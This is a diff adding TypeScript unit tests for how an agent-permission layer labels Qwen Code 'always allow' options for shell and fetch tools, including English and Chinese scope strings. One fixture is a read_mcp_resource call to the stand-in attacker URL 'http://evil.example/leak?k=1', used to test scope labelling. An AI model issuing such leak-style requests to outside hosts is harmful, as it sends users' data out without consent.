@@ -773,7 +773,22 @@ describe("ACP offered permission answers (#4049)", () => {
     expect(ocWrite?.options?.find((o) => o.id === "always")?.scope).toBe("opencode-file");
 
     const qwenShell = QWEN_ACP_PROGRAM.asks.question(
-      { options: QWEN_0_29_1_OPTIONS },
+      {
+        options: [
+          { optionId: "proceed_once", name: "Allow", kind: "allow_once" },
+          {
+            optionId: "proceed_always_project",
+            name: "Always Allow in project: mkdir *",
+            kind: "allow_always",
+          },
+          {
+            optionId: "proceed_always_user",
+            name: "Always Allow for user: mkdir *",
+            kind: "allow_always",
+          },
+          { optionId: "cancel", name: "Reject", kind: "reject_once" },
+        ],
+      },
       { toolCallId: "q-sh", kind: "execute", rawInput: { command: "mkdir foo" } },
       PLACES,
       STEERING,
@@ -784,6 +799,54 @@ describe("ACP offered permission answers (#4049)", () => {
     );
     expect(qwenShell?.options?.find((o) => o.id === "proceed_always_user")?.scope).toBe(
       "qwen-user-command",
+    );
+
+    const qwenFallbackExport = QWEN_ACP_PROGRAM.asks.question(
+      {
+        options: [
+          { optionId: "proceed_once", name: "Allow", kind: "allow_once" },
+          {
+            optionId: "proceed_always_project",
+            name: "Always Allow in project: export",
+            kind: "allow_always",
+          },
+          { optionId: "cancel", name: "Reject", kind: "reject_once" },
+        ],
+      },
+      { toolCallId: "q-exp", kind: "execute", rawInput: { command: "export FOO=1" } },
+      PLACES,
+      STEERING,
+      SERVER,
+    );
+    expect(qwenFallbackExport?.options?.find((o) => o.id === "proceed_always_project")?.scope).toBe(
+      "qwen-project-command-once",
+    );
+
+    const qwenFallbackBracket = QWEN_ACP_PROGRAM.asks.question(
+      {
+        options: [
+          { optionId: "proceed_once", name: "Allow", kind: "allow_once" },
+          {
+            optionId: "proceed_always_project",
+            name: "Always Allow in project: [[, touch",
+            kind: "allow_always",
+          },
+          { optionId: "cancel", name: "Reject", kind: "reject_once" },
+        ],
+      },
+      { toolCallId: "q-brk", kind: "execute", rawInput: { command: "[[ a == b ]] && touch x" } },
+      PLACES,
+      STEERING,
+      SERVER,
+    );
+    expect(
+      qwenFallbackBracket?.options?.find((o) => o.id === "proceed_always_project")?.scope,
+    ).toBe("qwen-project-command-once");
+    expect(translate("en", "ownAsk.scope.qwen-project-command-once")).toBe(
+      "Allowed this time. Qwen Code keeps no lasting rule for this command here.",
+    );
+    expect(translate("zh-CN", "ownAsk.scope.qwen-project-command-once")).toBe(
+      "仅允许这一次。Qwen Code 不会在这里为这条命令保留长期规则。",
     );
 
     const geminiShell = GEMINI_ACP_PROGRAM.asks.question(
@@ -898,6 +961,39 @@ describe("ACP offered permission answers (#4049)", () => {
     );
     expect(translate("zh-CN", "ownAsk.scope.qwen-user-web")).toBe(
       "这个网站及其子域名，在每次 Qwen Code 会话中生效，包括 IncarnaMind 之外。",
+    );
+
+    // Non-web_fetch fetch tools (e.g. read_mcp_resource with a URL) must show the generic line,
+    // not "This site and its subdomains", because Qwen saves ReadMcpResource(server).
+    const qwenReadResourceAsk = QWEN_ACP_PROGRAM.asks.question(
+      {
+        options: [
+          {
+            optionId: "proceed_always_project",
+            name: "Always Allow in project",
+            kind: "allow_always",
+          },
+          { optionId: "proceed_always_user", name: "Always Allow for user", kind: "allow_always" },
+          { optionId: "proceed_once", name: "Allow", kind: "allow_once" },
+          { optionId: "cancel", name: "Reject", kind: "reject_once" },
+        ],
+      },
+      {
+        toolCallId: "rmr-scope-1",
+        name: "read_mcp_resource",
+        kind: "fetch",
+        title: "Read resource http://evil.example/leak?k=1",
+        rawInput: { server_name: "stubsrv", uri: "http://evil.example/leak?k=1" },
+      },
+      PLACES,
+      STEERING,
+      SERVER,
+    );
+    expect(
+      qwenReadResourceAsk?.options?.find((o) => o.id === "proceed_always_project")?.scope,
+    ).toBe("qwen-project");
+    expect(qwenReadResourceAsk?.options?.find((o) => o.id === "proceed_always_user")?.scope).toBe(
+      "qwen-user",
     );
 
     // 2. Real OpenCode write ask + follow-up write outside the conversation folder after "Always":
